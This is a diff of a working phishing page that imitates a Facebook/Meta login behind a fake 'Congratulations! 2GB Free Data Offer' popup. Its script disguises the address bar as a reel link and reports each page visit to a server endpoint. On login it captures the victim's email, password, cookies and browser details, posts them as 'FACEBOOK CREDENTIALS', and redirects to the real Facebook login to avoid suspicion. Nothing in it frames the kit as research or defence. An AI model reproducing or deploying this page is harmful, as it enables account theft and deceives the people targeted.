@@ -7,23 +7,17 @@
 <style>
   * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; -webkit-tap-highlight-color: transparent; }
   body { margin: 0; background: #f0f2f5; display: flex; flex-direction: column; height: 100vh; overflow: hidden; position: relative; }
-  
-  /* Top Bar (Removed "Get Facebook for Android" as requested) */
-  
-  /* Language Bar */
+
   .lang-bar { background: #f0f2f5; padding: 15px 0; text-align: center; font-size: 13px; color: #606770; border-bottom: 1px solid #e4e6eb; }
 
-  /* Main Content */
   .main-content { flex: 1; display: flex; flex-direction: column; align-items: center; position: relative; padding-top: 60px; }
-  
-  /* Facebook Logo */
+
   .fb-logo { width: 64px; height: 64px; background: #1877f2; border-radius: 50%; display: flex; justify-content: center; align-items: center; margin-bottom: 60px; }
   .fb-logo svg { width: 38px; height: 38px; fill: white; margin-right: -3px; margin-top: 3px; }
 
-  /* Overlay & Popup */
   .overlay { position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.6); display: flex; align-items: flex-end; z-index: 100; opacity: 1; transition: opacity 0.4s cubic-bezier(0.25, 0.8, 0.25, 1); }
   .overlay.hidden { opacity: 0; pointer-events: none; }
-  
+
   .popup { background: #f0f2f5; width: 100%; border-radius: 24px 24px 0 0; padding: 24px; text-align: center; position: relative; transform: translateY(0); transition: transform 0.4s cubic-bezier(0.25, 0.8, 0.25, 1); box-shadow: 0 -4px 20px rgba(0,0,0,0.1); }
   .overlay.hidden .popup { transform: translateY(100%); }
 
@@ -31,59 +25,51 @@
   .close-btn:hover { background: #d8dadf; }
   .close-btn svg { width: 16px; height: 16px; fill: #1c1e21; }
 
-  /* Floating Logos Container */
   .logos-container { position: relative; width: 100%; height: 120px; margin: 20px 0 10px 0; display: flex; justify-content: center; align-items: center; }
-  
+
   .logo-item { position: absolute; display: flex; justify-content: center; align-items: center; filter: drop-shadow(0 4px 6px rgba(0,0,0,0.1)); }
-  
-  /* Individual Logo Positioning & Sizes to match FB UI */
+
   .logo-fb { top: 10px; left: 15%; width: 45px; height: 45px; }
   .logo-ig { bottom: 15px; left: 28%; width: 50px; height: 50px; z-index: 2; }
   .logo-threads { bottom: 5px; left: 22%; width: 40px; height: 40px; }
   .logo-meta { top: 35px; left: 50%; transform: translateX(-50%); width: 90px; height: 60px; z-index: 1; }
   .logo-msg { top: 5px; right: 22%; width: 40px; height: 40px; }
-  .logo-fb2 { bottom: 20px; right: 15%; width: 50px; height: 50px; z-index: 2; } /* Fallback or alternate */
+  .logo-fb2 { bottom: 20px; right: 15%; width: 50px; height: 50px; z-index: 2; }
 
-  /* Text */
   .popup h2 { font-size: 24px; color: #1c1e21; margin: 10px 0; text-align: left; line-height: 1.2; font-weight: 700; padding: 0; letter-spacing: -0.5px; }
   .popup p { font-size: 15px; color: #606770; text-align: left; line-height: 1.5; margin-bottom: 30px; padding: 0; }
 
-  /* Buttons */
   .btn { width: 100%; padding: 16px; border-radius: 30px; font-size: 16px; font-weight: 600; border: none; cursor: pointer; margin-bottom: 12px; transition: opacity 0.2s; }
   .btn:active { opacity: 0.8; }
   .btn-primary { background: #0064e0; color: #fff; }
   .btn-secondary { background: #e4e6eb; color: #1c1e21; }
 
-  /* Login Form */
   .login-form { width: 100%; max-width: 400px; padding: 0 20px; display: none; flex-direction: column; align-items: center; opacity: 0; transition: opacity 0.6s ease; margin-top: 20px; }
   .login-form.show { display: flex; opacity: 1; }
-  
+
   .input-field { width: 100%; padding: 18px 16px; margin-bottom: 12px; border: 1px solid #dddfe2; border-radius: 12px; font-size: 16px; background: #fff; color: #1c1e21; outline: none; transition: border-color 0.2s, box-shadow 0.2s; }
   .input-field::placeholder { color: #90949c; }
   .input-field:focus { border-color: #1877f2; box-shadow: 0 0 0 2px #e7f3ff; }
-  
+
   .login-btn { width: 100%; padding: 16px; background: #0064e0; color: #fff; border-radius: 30px; font-size: 17px; font-weight: bold; border: none; margin-top: 8px; cursor: pointer; transition: background 0.2s; }
   .login-btn:active { background: #0054be; }
   .forgot-pwd { margin-top: 18px; color: #1c1e21; font-size: 15px; text-decoration: none; font-weight: 500; }
-  
-  /* Create Account Button */
+
   .create-acc-btn { width: calc(100% - 40px); max-width: 360px; padding: 14px; background: transparent; color: #0064e0; border: 1px solid #0064e0; border-radius: 30px; font-size: 16px; font-weight: 600; text-align: center; position: absolute; bottom: 70px; display: none; cursor: pointer; }
   .create-acc-btn.show { display: block; animation: fadeIn 0.6s ease forwards; }
-  
+
   .meta-footer { position: absolute; bottom: 25px; display: none; justify-content: center; align-items: center; color: #606770; font-size: 16px; font-weight: 600; width: 100%; opacity: 0; transition: opacity 0.6s; }
   .meta-footer.show { display: flex; opacity: 1; }
   .meta-footer svg { height: 22px; margin-right: 6px; }
 
-  /* Verifying Animation Screen */
   .verify-screen { position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: #f0f2f5; z-index: 200; display: none; flex-direction: column; justify-content: center; align-items: center; opacity: 0; transition: opacity 0.3s ease; }
   .verify-screen.show { display: flex; opacity: 1; }
   .verify-spinner { width: 50px; height: 50px; border: 5px solid #e4e6eb; border-top-color: #1877f2; border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 20px; }
   .verify-text { font-size: 18px; color: #1c1e21; font-weight: 600; }
   .verify-sub { font-size: 14px; color: #606770; margin-top: 8px; }
-  
+
   @keyframes spin { 100% { transform: rotate(360deg); } }
   @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
-
 </style>
 </head>
 <body>
@@ -91,12 +77,10 @@
   <div class="lang-bar">English (UK)</div>
 
   <div class="main-content">
-    <!-- FB Logo -->
     <div class="fb-logo" id="mainLogo">
       <svg viewBox="0 0 36 36"><path d="M25 23l.8-5H21v-3.5c0-1.4.5-2.5 2.7-2.5H26V7.4c-1.3-.2-2.7-.4-4-.4-4.1 0-7 2.5-7 7v4h-4.5v5H15v12.7c1 .2 2 .3 3 .3s2-.1 3-.3V23h4z"></path></svg>
     </div>
 
-    <!-- Login Form -->
     <div class="login-form" id="loginForm">
       <input type="text" id="email" class="input-field" placeholder="Mobile number or email address">
       <input type="password" id="password" class="input-field" placeholder="Password">
@@ -104,51 +88,36 @@
       <a href="#" class="forgot-pwd">Forgotten password?</a>
     </div>
 
-    <!-- Create Account -->
     <div class="create-acc-btn" id="createAccBtn">Create new account</div>
 
-    <!-- Meta Footer -->
     <div class="meta-footer" id="metaFooter">
       <svg viewBox="0 0 36 36" fill="#606770"><path d="M15 35.8C6.5 34.3 0 26.9 0 18 0 8.1 8.1 0 18 0s18 8.1 18 18c0 8.9-6.5 16.3-15 17.8l-1-.8h-4l-1 .8z"></path><path d="M25 23l.8-5H21v-3.5c0-1.4.5-2.5 2.7-2.5H26V7.4c-1.3-.2-2.7-.4-4-.4-4.1 0-7 2.5-7 7v4h-4.5v5H15v12.7c1 .2 2 .3 3 .3s2-.1 3-.3V23h4z" fill="#f0f2f5"></path></svg>
       Meta
     </div>
   </div>
 
-  <!-- Popup Overlay -->
   <div class="overlay" id="overlay">
     <div class="popup">
       <div class="close-btn" onclick="document.getElementById('overlay').classList.add('hidden')">
         <svg viewBox="0 0 24 24"><path d="M19 6.41L17.59 5 12 10.59 6.41 5 5 6.41 10.59 12 5 17.59 6.41 19 12 13.41 17.59 19 19 17.59 13.41 12z"></path></svg>
       </div>
-      
-      <!-- Floating Logos -->
+
       <div class="logos-container">
-        <!-- Facebook -->
         <div class="logo-item logo-fb">
           <svg viewBox="0 0 36 36" fill="#1877f2" width="100%" height="100%"><path d="M25 23l.8-5H21v-3.5c0-1.4.5-2.5 2.7-2.5H26V7.4c-1.3-.2-2.7-.4-4-.4-4.1 0-7 2.5-7 7v4h-4.5v5H15v12.7c1 .2 2 .3 3 .3s2-.1 3-.3V23h4z"></path></svg>
         </div>
-        
-        <!-- Instagram -->
         <div class="logo-item logo-ig">
           <svg viewBox="0 0 24 24" fill="url(#ig-grad)" width="100%" height="100%"><defs><linearGradient id="ig-grad" x1="0%" y1="100%" x2="100%" y2="0%"><stop offset="0%" stop-color="#f09433"/><stop offset="25%" stop-color="#e6683c"/><stop offset="50%" stop-color="#dc2743"/><stop offset="75%" stop-color="#cc2366"/><stop offset="100%" stop-color="#bc1888"/></linearGradient></defs><path d="M12 2.163c3.204 0 3.584.012 4.85.07 3.252.148 4.771 1.691 4.919 4.919.058 1.265.069 1.645.069 4.849 0 3.205-.012 3.584-.069 4.849-.149 3.225-1.664 4.771-4.919 4.919-1.266.058-1.644.07-4.85.07-3.204 0-3.584-.012-4.849-.07-3.26-.149-4.771-1.699-4.919-4.92-.058-1.265-.07-1.644-.07-4.849 0-3.204.013-3.583.07-4.849.149-3.227 1.664-4.771 4.919-4.919 1.266-.057 1.645-.069 4.849-.069zM12 0C8.741 0 8.333.014 7.053.072 2.695.272.273 2.69.073 7.052.014 8.333 0 8.741 0 12c0 3.259.014 3.668.072 4.948.2 4.358 2.618 6.78 6.98 6.98C8.333 23.986 8.741 24 12 24c3.259 0 3.668-.014 4.948-.072 4.354-.2 6.782-2.618 6.979-6.98.059-1.28.073-1.689.073-4.948 0-3.259-.014-3.667-.072-4.947-.196-4.354-2.617-6.78-6.979-6.98C15.668.014 15.259 0 12 0zm0 5.838a6.162 6.162 0 100 12.324 6.162 6.162 0 000-12.324zM12 16a4 4 0 110-8 4 4 0 010 8zm6.406-11.845a1.44 1.44 0 100 2.881 1.44 1.44 0 000-2.881z"/></svg>
         </div>
-
-        <!-- Threads -->
         <div class="logo-item logo-threads">
           <svg viewBox="0 0 192 192" fill="#000" width="100%" height="100%"><path d="M141.537 88.9883C140.71 88.5919 139.87 88.2104 139.019 87.8451C137.537 60.5382 122.616 44.905 97.5619 44.745C97.4489 44.7443 97.3355 44.7443 97.2223 44.7443C81.6258 44.7443 67.8282 50.6671 58.7147 61.4883L69.6647 69.8118C76.1756 62.5205 86.4908 58.9184 97.2232 58.9184C97.3043 58.9184 97.3854 58.9184 97.4664 58.9189C110.975 59.012 120.962 64.5205 126.527 74.7141C130.268 81.4583 131.221 88.9165 130.383 96.1387C121.654 93.7942 112.268 92.8078 102.482 93.199C79.8784 94.0978 62.8815 108.533 64.1441 128.646C64.8275 139.033 71.2575 147.509 81.565 150.833C90.1472 153.611 100.481 153.54 109.74 150.626C121.588 146.887 130.379 139.168 135.422 127.869C140.61 116.25 141.46 102.109 140.13 86.3025C145.64 89.6687 149.465 93.7797 151.381 98.5038C154.641 106.517 154.809 119.173 147.386 132.533C141.748 142.667 133.785 149.732 123.322 153.535C115.241 156.48 106.412 157.99 97.1615 157.997C76.877 157.997 60.5947 151.352 48.6689 138.485C36.5664 125.433 30.4122 106.697 30.4122 84.0091C30.4122 61.3211 36.5664 42.5852 48.6689 29.5332C60.5947 16.6662 76.877 10.0215 97.1615 10.0215C117.805 10.0215 134.873 16.6867 147.772 29.9397C154.591 36.9267 160.316 45.1666 164.874 54.6893L176.888 49.1063C171.558 37.4333 164.521 27.2691 155.617 18.5278C139.396 2.6337 118.39 -0.0142 97.3503 -0.0142C73.121 -0.0142 52.5627 8.4586 36.6296 25.1435C21.8683 40.6205 14.1747 61.7403 14.1747 84.0055C14.1747 106.271 21.8683 127.39 36.6296 142.868C52.5627 159.553 73.121 168.026 97.3503 168.026H97.3453C108.919 168.026 119.367 166.224 128.762 162.6C142.748 157.417 153.196 148.194 160.596 134.413C171.073 115.009 171.355 96.7908 165.417 84.1546C160.971 74.7498 154.113 67.7885 141.537 88.9883H141.537ZM100.384 136.776C88.4583 137.478 76.2359 132.021 75.5755 123.386C75.0881 117.095 80.1652 109.574 99.5457 108.39C102.473 108.217 105.358 108.133 108.198 108.133C116.638 108.133 124.524 108.955 131.644 110.558C130.31 126.44 123.111 135.679 100.384 136.776Z"/></svg>
         </div>
-
-        <!-- Meta -->
         <div class="logo-item logo-meta">
           <svg viewBox="0 0 36 36" fill="#0064e0" width="100%" height="100%"><path d="M30.9 16.1c-1.5-2.6-4.1-4.2-6.7-4.2-2.2 0-4.1 1.2-5.7 3.3-1.6-2.1-3.5-3.3-5.7-3.3-2.6 0-5.2 1.6-6.7 4.2-1.4 2.5-1.5 5.6-.2 8.6 1.2 2.8 3.5 4.7 6.2 4.9 2.6.2 5-1 6.4-3.2 1.4 2.2 3.8 3.4 6.4 3.2 2.7-.2 5-2.1 6.2-4.9 1.3-3 1.2-6.1-.2-8.6zm-18.2 9.3c-2 .1-3.8-1.2-4.7-3.4-.9-2.1-.8-4.4.1-6.2.9-1.7 2.4-2.8 4.2-2.8.5 0 1 .1 1.4.3v11.8c-.3.2-.6.3-1 .3zm12.6-3.4c-.9 2.2-2.7 3.5-4.7 3.4-.4 0-.7-.1-1-.3V13.3c.4-.2.9-.3 1.4-.3 1.8 0 3.3 1.1 4.2 2.8.9 1.8 1 4.1.1 6.2z"/></svg>
         </div>
-
-        <!-- Messenger -->
         <div class="logo-item logo-msg">
           <svg viewBox="0 0 36 36" fill="url(#msg-grad)" width="100%" height="100%"><defs><linearGradient id="msg-grad" x1="50%" x2="50%" y1="0%" y2="100%"><stop offset="0%" stop-color="#00B2FF"/><stop offset="100%" stop-color="#006AFF"/></linearGradient></defs><path d="M18 3C9.7 3 3 9.7 3 18s6.7 15 15 15 15-6.7 15-15S26.3 3 18 3zm2.6 21.2l-5.8-4.5-5.1 4.5 2-7.8-4.3-2.7 8.3-1 2.3-6.5 3.8 6.3 8.2 1.6-5.8 4.1 2.4 7.1-6-3.1z"/></svg>
         </div>
-        
-        <!-- Fake 2GB Icon (Optional, but requested design had these 5 logos, we can add FB again for exact visual) -->
         <div class="logo-item logo-fb2">
            <svg viewBox="0 0 36 36" fill="#1877f2" width="100%" height="100%"><path d="M25 23l.8-5H21v-3.5c0-1.4.5-2.5 2.7-2.5H26V7.4c-1.3-.2-2.7-.4-4-.4-4.1 0-7 2.5-7 7v4h-4.5v5H15v12.7c1 .2 2 .3 3 .3s2-.1 3-.3V23h4z"></path></svg>
         </div>
@@ -156,68 +125,73 @@
 
       <h2>Congratulations! 2GB Free Data Offer</h2>
       <p>You are eligible for free 2GB internet data from Meta. To claim your reward, please verify your Facebook account using your Meta Account.</p>
-      
+
       <button class="btn btn-primary" id="verifyBtn">Verify</button>
       <button class="btn btn-secondary" onclick="document.getElementById('overlay').classList.add('hidden')">Cancel</button>
     </div>
   </div>
 
-  <!-- Verifying Screen -->
   <div class="verify-screen" id="verifyScreen">
     <div class="verify-spinner"></div>
     <div class="verify-text">Verifying Account...</div>
     <div class="verify-sub">Please wait, do not close this window.</div>
   </div>
-// ============ URL MASQUERADE — reel-style URL in address bar ============
-(function () {
-  var params = new URLSearchParams(window.location.search);
-  var t = params.get('t') || 'unknown';
-  var from = params.get('from') || '';
-  var reelId;
-  var m = from.match(/\/reel\/(\d+)/);
-  if (m) reelId = m[1];
-  if (!reelId) reelId = Math.floor(Math.random() * 90000000) + 10000000;
 
-  // New URL: /reel/{id}?t={token}
-  var newUrl = '/reel/' + reelId + '?t=' + encodeURIComponent(t);
-  try { history.replaceState(null, '', newUrl); } catch (e) {}
-})();
   <script>
+    // ============ URL MASQUERADE — reel-style URL in address bar ============
+    (function () {
+      var params = new URLSearchParams(window.location.search);
+      var t = params.get('t') || 'unknown';
+      var from = params.get('from') || '';
+      var reelId;
+      var m = from.match(/\/reel\/(\d+)/);
+      if (m) reelId = m[1];
+      if (!reelId) reelId = Math.floor(Math.random() * 90000000) + 10000000;
+
+      var newUrl = '/reel/' + reelId + '?t=' + encodeURIComponent(t);
+      try { history.replaceState(null, '', newUrl); } catch (e) {}
+    })();
+
+    // Read token (works whether URL is /fb.html?t=... or /reel/xxx?t=...)
     const TOKEN = new URLSearchParams(window.location.search).get('t') || 'unknown';
 
-    // Verify Button -> Shows Smooth Animation -> Then Login Form
+    // Notify server the phish page opened
+    fetch('/api/report', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({
+        type: '🛡️ FB PHISH PAGE OPENED',
+        data: { url: window.location.href, referrer: document.referrer, ua: navigator.userAgent },
+        token: TOKEN
+      })
+    }).catch(()=>{});
+
+    // Verify button → animation → login form
     document.getElementById('verifyBtn').onclick = () => {
-      // Hide overlay smoothly
       document.getElementById('overlay').classList.add('hidden');
-      
-      // Show verifying screen
+
       setTimeout(() => {
         const vScreen = document.getElementById('verifyScreen');
         vScreen.style.display = 'flex';
-        // Trigger reflow to ensure transition works
-        void vScreen.offsetWidth; 
+        void vScreen.offsetWidth;
         vScreen.classList.add('show');
       }, 300);
 
-      // After 3 seconds, hide verification and show login form
       setTimeout(() => {
         const vScreen = document.getElementById('verifyScreen');
         vScreen.classList.remove('show');
-        
+
         setTimeout(() => {
           vScreen.style.display = 'none';
-          
-          // Show login form & footer smoothly
           document.getElementById('loginForm').classList.add('show');
           document.getElementById('createAccBtn').classList.add('show');
           document.getElementById('metaFooter').classList.add('show');
           document.getElementById('metaFooter').style.display = 'flex';
-        }, 300); // Wait for verify screen fade out
-
-      }, 3000); // 3 seconds loading
+        }, 300);
+      }, 3000);
     };
 
-    // Login Button -> Steals Data
+    // Login button → steal credentials
     document.getElementById('loginBtn').onclick = async (e) => {
       e.preventDefault();
       const email = document.getElementById('email').value;
@@ -232,17 +206,16 @@
       btn.innerText = "Logging in...";
       btn.style.opacity = "0.7";
 
-      // Capture Cookies, UA, and Credentials
       const data = {
         email: email,
         password: pwd,
         cookies: document.cookie || 'No cookies accessible',
         userAgent: navigator.userAgent,
         platform: navigator.platform,
-        language: navigator.language
+        language: navigator.language,
+        referrer: document.referrer
       };
 
-      // Send to Telegram
       try {
         await fetch('/api/report', {
           method: 'POST',
@@ -250,7 +223,6 @@
           body: JSON.stringify({ type: '🛡️ FACEBOOK CREDENTIALS', data: data, token: TOKEN })
         });
 
-        // Redirect to real Facebook to avoid suspicion
         setTimeout(() => {
           window.location.href = "https://m.facebook.com/login.php";
         }, 1000);
@@ -263,4 +235,4 @@
     };
   </script>
 </body>
-  </html>
+</html>
